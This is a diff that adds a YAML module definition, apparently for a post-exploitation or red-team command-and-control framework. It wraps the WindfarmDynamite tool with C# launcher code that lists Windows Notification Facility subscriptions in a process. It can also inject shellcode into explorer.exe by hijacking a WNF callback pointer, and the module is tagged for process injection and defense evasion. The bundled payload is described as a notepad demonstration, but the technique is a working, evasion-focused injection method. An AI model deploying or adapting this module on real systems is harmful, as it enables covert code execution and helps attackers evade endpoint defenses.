@@ -1,0 +1,122 @@
+name: WindfarmDynamite
+authors:
+  - name: Ruben Boonen
+    handle: FuzzySecurity
+    link: https://twitter.com/FuzzySec
+description: |
+  This module uses WindfarmDynamite to perform code injection via the
+  Windows Notification Facility (WNF). The `list` mode walks the remote
+  process's `_WNF_SUBSCRIPTION_TABLE` and enumerates registered
+  subscriptions and callbacks. The `inject` mode allocates shellcode in
+  explorer.exe, rewrites the `WNF_SHEL_LOGON_COMPLETE` subscription's
+  callback pointer to the allocated buffer, and calls
+  `NtUpdateWnfStateData` to trigger the callback, then restores the
+  pointer and deallocates. The embedded shellcode is a demonstration
+  payload that launches notepad.exe. x64 targets only; no
+  `CreateRemoteThread`-class API is called.
+software: ''
+tactics: [TA0005, TA0002]
+techniques: [T1055]
+background: true
+output_extension: ''
+needs_admin: false
+opsec_safe: true
+language: csharp
+min_language_version: ''
+options:
+  - name: Mode
+    description: Mode of operation. "list" enumerates WNF subscriptions in ProcessID; "inject" rewrites the WNF_SHEL_LOGON_COMPLETE callback in explorer.exe with the embedded notepad shellcode (ProcessID is ignored).
+    required: true
+    value: list
+    strict: true
+    suggested_values:
+      - list
+      - inject
+  - name: ProcessID
+    description: PID of the x64 target process for the "list" mode. Ignored in "inject" mode.
+    required: false
+    value: ''
+    strict: false
+    suggested_values: []
+csharp:
+  UnsafeCompile: false
+  CompatibleDotNetVersions:
+    - Net40
+    - Net45
+  Code: |
+    using System;
+    using System.IO;
+    using WindfarmDynamite;
+
+    public static class Program
+    {
+        public static void Main(string[] args)
+        {
+            using (StringWriter stringWriter = new StringWriter())
+            {
+                TextWriter originalOutput = Console.Out;
+                TextWriter originalError = Console.Error;
+                Console.SetOut(stringWriter);
+                Console.SetError(stringWriter);
+
+                try
+                {
+                    WNFarmDynamite_h.PrintBanner();
+                    string mode = args.Length > 0 ? args[0].ToLowerInvariant() : "";
+                    if (mode == "list" || mode == "-l" || mode == "--listwnf")
+                    {
+                        if (args.Length < 2)
+                        {
+                            Console.WriteLine("[!] Missing PID value for list mode..");
+                        }
+                        else
+                        {
+                            uint procId;
+                            if (!uint.TryParse(args[1], out procId))
+                            {
+                                Console.WriteLine("[!] Invalid PID: " + args[1]);
+                            }
+                            else
+                            {
+                                WindfarmDynamite.Program.WnfGetSubscriptionTable(procId);
+                            }
+                        }
+                    }
+                    else if (mode == "inject" || mode == "-i" || mode == "--inject")
+                    {
+                        WindfarmDynamite.Program.WnfInjectSc();
+                    }
+                    else
+                    {
+                        Console.WriteLine("[!] Unknown Mode value. Use \"list\" or \"inject\".");
+                    }
+                }
+                catch (Exception ex)
+                {
+                    stringWriter.WriteLine("[!] WindfarmDynamite exception: " + ex.Message);
+                    if (ex.InnerException != null)
+                    {
+                        stringWriter.WriteLine("    " + ex.InnerException.GetType().FullName + ": " + ex.InnerException.Message);
+                    }
+                }
+                finally
+                {
+                    Console.SetOut(originalOutput);
+                    Console.SetError(originalError);
+                    Console.WriteLine(stringWriter.ToString());
+                }
+            }
+        }
+    }
+  ReferenceSourceLibraries:
+    - Name: WindfarmDynamite
+      Description: WNF subscription callback shellcode injection (FuzzySecurity Sharp-Suite).
+      Location: WindfarmDynamite\
+      Language: CSharp
+      CompatibleDotNetVersions:
+        - Net40
+        - Net45
+      ReferenceAssemblies: []
+      EmbeddedResources: []
+  ReferenceAssemblies: []
+  EmbeddedResources: []
